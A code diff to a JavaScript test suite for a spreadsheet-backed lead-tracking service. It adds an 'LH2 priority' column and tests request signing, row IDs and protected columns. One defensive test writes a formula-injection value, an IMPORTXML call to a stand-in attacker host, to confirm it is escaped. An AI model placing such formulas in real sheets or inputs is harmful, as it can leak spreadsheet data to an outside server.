@@ -14,6 +14,7 @@ const makeSheet = (name, cells) => ({
   getLastRow: () => cells().length,
   getLastColumn: () => cells()[0].length,
   getMaxRows: () => 1000,
+  insertColumnAfter: (col) => cells().forEach((row) => row.splice(col, 0, '')),
   setFrozenRows() {},
   getRange(row, col, rows = 1, cols = 1) {
     const range = {
@@ -82,12 +83,31 @@ function send(request, { secret = SECRET, age = 0, tamper = (x) => x } = {}) {
 }
 
 const read = () => send({ action: 'read' }).rows;
-const addRow = (company, website = '') => grid.push([company, website, ...Array(10).fill('')]);
+const addRow = (company, website = '') => grid.push([company, website, ...Array(11).fill('')]);
 
 test('an empty Sheet gets its header row', () => {
   assert.deepEqual(read(), []);
   assert.equal(grid[0][0], 'Company');
-  assert.equal(grid[0][11], 'Row ID');
+  assert.equal(grid[0][12], 'Row ID');
+});
+
+test('an older Sheet works without the new column, and setup adds it beside the verdict', () => {
+  read();
+  addRow('Acme', 'acme.example');
+  const id = read()[0]['Row ID'];
+  const place = grid[0].indexOf('LH2 priority');
+  grid.forEach((row) => row.splice(place, 1));
+  const write = () => send({ action: 'write', updates: [{ id, values: { Verdict: 'PURSUE', 'LH2 priority': 'HIGH' } }] });
+  assert.ok(!('LH2 priority' in read()[0]));
+  assert.deepEqual(write().written, [id]);
+  assert.ok(!grid[1].includes('HIGH'));
+  script.addNewColumn_();
+  script.addNewColumn_(); // A second time changes nothing.
+  assert.equal(grid[0].filter((name) => name === 'LH2 priority').length, 1);
+  assert.equal(grid[0][grid[0].indexOf('Verdict') + 1], 'LH2 priority');
+  write();
+  const { Company, Verdict, 'LH2 priority': priority, 'Row ID': same } = read()[0];
+  assert.deepEqual([Company, Verdict, priority, same], ['Acme', 'PURSUE', 'HIGH', id]);
 });
 
 test('new rows get an ID once and keep it', () => {
@@ -106,7 +126,7 @@ test('a copied row and a made-up ID both get a new ID', () => {
   const original = read()[0]['Row ID'];
   grid.push([...grid[1]]);
   addRow('Other');
-  grid[3][11] = 'my own id';
+  grid[3][12] = 'my own id';
   const ids = read().map((row) => row['Row ID']);
   assert.equal(ids[0], original);
   assert.equal(new Set(ids).size, 3);
@@ -142,7 +162,7 @@ test('a deleted row is reported and reviewer columns cannot be overwritten', () 
     updates: [{ id: 'gone', values: { Status: 'x' } }, { id, values: { Company: 'Hacked', 'Row ID': 'x' } }],
   });
   assert.deepEqual(reply.missing, ['gone']);
-  assert.deepEqual([grid[1][0], grid[1][11]], ['Acme', id]);
+  assert.deepEqual([grid[1][0], grid[1][12]], ['Acme', id]);
 });
 
 test('website text cannot become a formula', () => {
@@ -150,7 +170,7 @@ test('website text cannot become a formula', () => {
   addRow('Acme');
   const id = read()[0]['Row ID'];
   send({ action: 'write', updates: [{ id, values: { Why: '=IMPORTXML("http://evil.example")' } }] });
-  assert.ok(grid[1][5].startsWith("'="));
+  assert.ok(grid[1][6].startsWith("'="));
 });
 
 test('unsigned, wrongly signed, old and altered requests are refused', () => {
